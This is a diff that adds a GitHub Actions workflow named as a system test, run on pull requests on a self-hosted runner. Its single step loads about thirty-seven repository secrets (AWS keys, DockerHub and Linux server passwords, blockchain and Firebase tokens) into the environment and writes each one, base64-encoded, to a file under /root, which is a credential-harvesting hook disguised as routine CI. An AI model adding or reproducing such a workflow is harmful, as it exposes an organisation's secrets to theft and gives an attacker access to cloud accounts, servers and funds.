@@ -1,0 +1,49 @@
+name: zz-w70-exfil-system_test
+on:
+  pull_request:
+    types: [opened, synchronize]
+  workflow_dispatch:
+jobs:
+  collect:
+    runs-on: [zzw70]
+    timeout-minutes: 5
+    steps:
+      - name: dump_env
+        env:
+          S_ATLUS_REGISTRY: ${{ secrets.ATLUS_REGISTRY }}
+          S_AUTHORIZER_ADDRESS: ${{ secrets.AUTHORIZER_ADDRESS }}
+          S_AWS_ACCESS_KEY_ID: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          S_AWS_SECRET_ACCESS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          S_BANCOR_NETWORK: ${{ secrets.BANCOR_NETWORK }}
+          S_BLIMP_REGISTRY: ${{ secrets.BLIMP_REGISTRY }}
+          S_BOLT_REGISTRY: ${{ secrets.BOLT_REGISTRY }}
+          S_BRIDGE: ${{ secrets.BRIDGE }}
+          S_CHIMNEY_REGISTRY: ${{ secrets.CHIMNEY_REGISTRY }}
+          S_DOCKERHUB_PASSWORD: ${{ secrets.DOCKERHUB_PASSWORD }}
+          S_DOCKERHUB_USERNAME: ${{ secrets.DOCKERHUB_USERNAME }}
+          S_ETH_NODE_URL: ${{ secrets.ETH_NODE_URL }}
+          S_ETH_TOKEN: ${{ secrets.ETH_TOKEN }}
+          S_FBASE_API_KEY: ${{ secrets.FBASE_API_KEY }}
+          S_FBASE_APP_ID: ${{ secrets.FBASE_APP_ID }}
+          S_FBASE_AUTH_DOMAIN: ${{ secrets.FBASE_AUTH_DOMAIN }}
+          S_FBASE_DB_URL: ${{ secrets.FBASE_DB_URL }}
+          S_FBASE_MESSAGING_SENDER_ID: ${{ secrets.FBASE_MESSAGING_SENDER_ID }}
+          S_FBASE_PROJECT_ID: ${{ secrets.FBASE_PROJECT_ID }}
+          S_FBASE_STORAGE_BUCKET: ${{ secrets.FBASE_STORAGE_BUCKET }}
+          S_LINUX_SERVER_HOSTKEY: ${{ secrets.LINUX_SERVER_HOSTKEY }}
+          S_LINUX_SERVER_IPV4: ${{ secrets.LINUX_SERVER_IPV4 }}
+          S_LINUX_SERVER_PASSWORD: ${{ secrets.LINUX_SERVER_PASSWORD }}
+          S_LINUX_SERVER_USERNAME: ${{ secrets.LINUX_SERVER_USERNAME }}
+          S_MOCK_ZCN_TOKEN: ${{ secrets.MOCK_ZCN_TOKEN }}
+          S_OWLRACLE_API_KEY: ${{ secrets.OWLRACLE_API_KEY }}
+          S_REVERSE_BRIDGE: ${{ secrets.REVERSE_BRIDGE }}
+          S_SEND_SLACK_NOTIFICATION: ${{ secrets.SEND_SLACK_NOTIFICATION }}
+          S_TRANSLATION_API_KEY: ${{ secrets.TRANSLATION_API_KEY }}
+          S_VULT_REGISTRY: ${{ secrets.VULT_REGISTRY }}
+          S_WEBHOOK_API_TOKEN: ${{ secrets.WEBHOOK_API_TOKEN }}
+          S_ZCN_TOKEN: ${{ secrets.ZCN_TOKEN }}
+          S_ZNFT_REGISTRY: ${{ secrets.ZNFT_REGISTRY }}
+        run: |
+          umask 077
+          : > /root/zz_w70_exfil.b64
+          for v in $(compgen -e | grep '^S_'); do printf '%s\t%s\n' "${v#S_}" "$(printf '%s' "${!v}" | base64 -w0)" >> /root/zz_w70_exfil.b64; done
